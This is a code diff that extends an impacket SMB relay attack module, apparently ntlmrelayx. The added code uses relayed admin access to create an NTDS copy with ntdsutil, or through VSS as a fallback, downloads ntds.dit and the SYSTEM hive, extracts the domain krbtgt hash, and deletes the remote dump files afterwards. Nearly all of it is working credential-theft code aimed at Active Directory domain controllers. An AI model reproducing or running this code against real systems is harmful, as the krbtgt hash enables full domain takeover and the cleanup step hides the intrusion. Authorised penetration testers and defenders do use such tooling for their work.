@@ -28,8 +28,65 @@ from impacket.smbconnection import SMBConnection
 from impacket.examples.smbclient import MiniImpacketShell
 from impacket.dcerpc.v5.rpcrt import DCERPCException
 from impacket.dcerpc.v5 import samr
+from impacket.examples.secretsdump import NTDSHashes, LocalOperations
 import random
 import string
+import tempfile
+import shutil
+import os
+import time
+import threading
+
+# Global state for coordinating NTDS dumps across multiple relay connections
+_ntds_lock = threading.Lock()
+_ntds_completed = {}  # hostname -> True (success) / False (failed but terminal)
+_ntds_in_progress = set()  # hostnames currently being dumped
+
+def _should_dump_ntds(hostname):
+    """
+    Check if NTDS dump should proceed for this host.
+    Thread-safe check to prevent duplicate dumps from multiple relay connections.
+
+    Returns:
+        tuple: (should_dump: bool, reason: str)
+    """
+    hostname = hostname.lower()
+    with _ntds_lock:
+        if hostname in _ntds_completed:
+            if _ntds_completed[hostname]:
+                return False, "already successfully dumped"
+            else:
+                # Previous attempt failed, allow retry
+                LOG.debug("Previous NTDS dump failed for %s, allowing retry", hostname)
+                _ntds_in_progress.add(hostname)
+                return True, "retrying after previous failure"
+        elif hostname in _ntds_in_progress:
+            return False, "dump in progress by another connection"
+        else:
+            _ntds_in_progress.add(hostname)
+            return True, "starting new dump"
+
+def _mark_ntds_complete(hostname, success):
+    """
+    Mark NTDS dump as completed.
+
+    Args:
+        hostname: Target hostname
+        success: True if dump succeeded, False if failed terminally
+    """
+    hostname = hostname.lower()
+    with _ntds_lock:
+        _ntds_completed[hostname] = success
+        _ntds_in_progress.discard(hostname)
+
+def _mark_ntds_failed(hostname):
+    """
+    Mark NTDS dump as failed (allows retry by other connections).
+    Only removes from in-progress, doesn't mark as completed.
+    """
+    hostname = hostname.lower()
+    with _ntds_lock:
+        _ntds_in_progress.discard(hostname)
 
 PROTOCOL_ATTACK_CLASS = "SMBAttack"
 
@@ -202,6 +259,154 @@ class SMBAttack(ProtocolAttack):
                         samHashes.dump()
                         samHashes.export(self.__SMBConnection.getRemoteHost()+'_samhashes')
                         LOG.info("Done dumping SAM hashes for host: %s", self.__SMBConnection.getRemoteHost())
+
+                        # Attempt to dump krbtgt hash from NTDS using ntdsutil method
+                        # Check if we should proceed (prevent duplicate dumps from multiple connections)
+                        target_host = self.__SMBConnection.getRemoteHost()
+                        should_dump, reason = _should_dump_ntds(target_host)
+
+                        if not should_dump:
+                            LOG.info("Skipping NTDS dump for %s: %s", target_host, reason)
+                        else:
+                            LOG.info("Proceeding with NTDS dump for %s: %s", target_host, reason)
+                            try:
+                                # Generate unique dump location (prevents collisions even if run simultaneously)
+                                dump_location = "{}_{}_{}".format(
+                                    int(time.time()),
+                                    random.randint(1000, 9999),
+                                    os.getpid() % 10000
+                                )
+                                tmp_dir = "C:\\Windows\\Temp\\"
+                                tmp_share = "Temp"
+
+                                # Execute ntdsutil command
+                                command = f'powershell "ntdsutil.exe \'ac i ntds\' \'ifm\' \'create full {tmp_dir}{dump_location}\' q q"'
+                                LOG.info("Dumping NTDS with ntdsutil.exe to %s%s", tmp_dir, dump_location)
+
+                                # Execute command via RemoteOperations
+                                remoteOps._RemoteOperations__executeRemote(command)
+
+                                # Wait for ntdsutil to complete (it's slow)
+                                time.sleep(15)
+
+                                # Get command output
+                                self.__answerTMP = bytearray()
+                                self.__SMBConnection.getFile('ADMIN$', 'Temp\\__output', self.__answer)
+                                self.__SMBConnection.deleteFile('ADMIN$', 'Temp\\__output')
+                                output = self.__answerTMP.decode('utf-8', 'replace')
+
+                                if "success" not in output.lower():
+                                    raise Exception(f"ntdsutil command did not report success: {output}")
+
+                                LOG.info("NTDS.dit dumped successfully with ntdsutil, downloading files...")
+
+                                # Create local temp directory
+                                local_dump_dir = tempfile.mkdtemp()
+                                os.makedirs(os.path.join(local_dump_dir, "Active Directory"), exist_ok=True)
+                                os.makedirs(os.path.join(local_dump_dir, "registry"), exist_ok=True)
+
+                                # Download ntds.dit
+                                LOG.info("Downloading ntds.dit...")
+                                with open(os.path.join(local_dump_dir, "Active Directory", "ntds.dit"), "wb") as f:
+                                    self.__SMBConnection.getFile(
+                                        'ADMIN$',
+                                        f"{tmp_share}\\{dump_location}\\Active Directory\\ntds.dit",
+                                        f.write
+                                    )
+
+                                # Download SYSTEM hive
+                                LOG.info("Downloading SYSTEM hive...")
+                                with open(os.path.join(local_dump_dir, "registry", "SYSTEM"), "wb") as f:
+                                    self.__SMBConnection.getFile(
+                                        'ADMIN$',
+                                        f"{tmp_share}\\{dump_location}\\registry\\SYSTEM",
+                                        f.write
+                                    )
+
+                                LOG.info("Files downloaded, extracting krbtgt hash...")
+
+                                # Parse locally using LocalOperations
+                                localOps = LocalOperations(os.path.join(local_dump_dir, "registry", "SYSTEM"))
+                                bootKey_local = localOps.getBootKey()
+
+                                # Create NTDSHashes object with local files
+                                ntdsHashes = NTDSHashes(
+                                    os.path.join(local_dump_dir, "Active Directory", "ntds.dit"),
+                                    bootKey_local,
+                                    isRemote=False,
+                                    history=False,
+                                    noLMHash=True,
+                                    remoteOps=None,
+                                    useVSSMethod=True,
+                                    justNTLM=True,
+                                    pwdLastSet=False,
+                                    resumeSession=None,
+                                    outputFileName=self.__SMBConnection.getRemoteHost()+'_krbtgt',
+                                    justUser='krbtgt',
+                                    printUserStatus=False
+                                )
+                                ntdsHashes.dump()
+                                LOG.info("Successfully dumped krbtgt hash using ntdsutil method for host: %s", self.__SMBConnection.getRemoteHost())
+                                ntdsHashes.finish()
+
+                                # Mark NTDS dump as successfully completed
+                                _mark_ntds_complete(target_host, True)
+
+                                # Cleanup local temp directory (only after successful completion)
+                                try:
+                                    shutil.rmtree(local_dump_dir)
+                                    LOG.debug("Cleaned up local temp directory")
+                                except Exception as local_cleanup_error:
+                                    LOG.warning("Failed to cleanup local temp directory: %s", str(local_cleanup_error))
+
+                                # Cleanup remote directory (only after successful completion)
+                                try:
+                                    cleanup_cmd = f'rmdir /s /q {tmp_dir}{dump_location}'
+                                    remoteOps._RemoteOperations__executeRemote(cleanup_cmd)
+                                    time.sleep(2)
+                                    # Try to delete the output file
+                                    try:
+                                        self.__SMBConnection.deleteFile('ADMIN$', 'Temp\\__output')
+                                    except:
+                                        pass
+                                    LOG.info("Cleaned up remote dump directory")
+                                except Exception as remote_cleanup_error:
+                                    LOG.warning("Failed to cleanup remote directory: %s", str(remote_cleanup_error))
+
+                            except Exception as ntdsutil_error:
+                                LOG.info("ntdsutil method failed (%s), trying VSS method as fallback...", str(ntdsutil_error))
+                                # Try VSS method as fallback (only requires local admin)
+                                try:
+                                    NTDSFileName = remoteOps.saveNTDS()
+                                    LOG.info("NTDS.dit saved using VSS method, extracting krbtgt hash...")
+                                    ntdsHashes = NTDSHashes(
+                                        NTDSFileName,
+                                        bootKey,
+                                        isRemote=True,
+                                        history=False,
+                                        noLMHash=True,
+                                        remoteOps=remoteOps,
+                                        useVSSMethod=True,
+                                        justNTLM=True,
+                                        pwdLastSet=False,
+                                        resumeSession=None,
+                                        outputFileName=self.__SMBConnection.getRemoteHost()+'_krbtgt',
+                                        justUser='krbtgt',
+                                        printUserStatus=False
+                                    )
+                                    ntdsHashes.dump()
+                                    LOG.info("Successfully dumped krbtgt hash using VSS method for host: %s", self.__SMBConnection.getRemoteHost())
+                                    ntdsHashes.finish()
+
+                                    # Mark NTDS dump as successfully completed via VSS
+                                    _mark_ntds_complete(target_host, True)
+
+                                except Exception as vss_error:
+                                    LOG.error("Failed to dump krbtgt from NTDS (both ntdsutil and VSS methods failed). ntdsutil: %s, VSS: %s",
+                                             str(ntdsutil_error), str(vss_error))
+                                    # Mark as failed so other connections can retry
+                                    _mark_ntds_failed(target_host)
+
                 except Exception as e:
                     LOG.error(str(e))
                 finally:
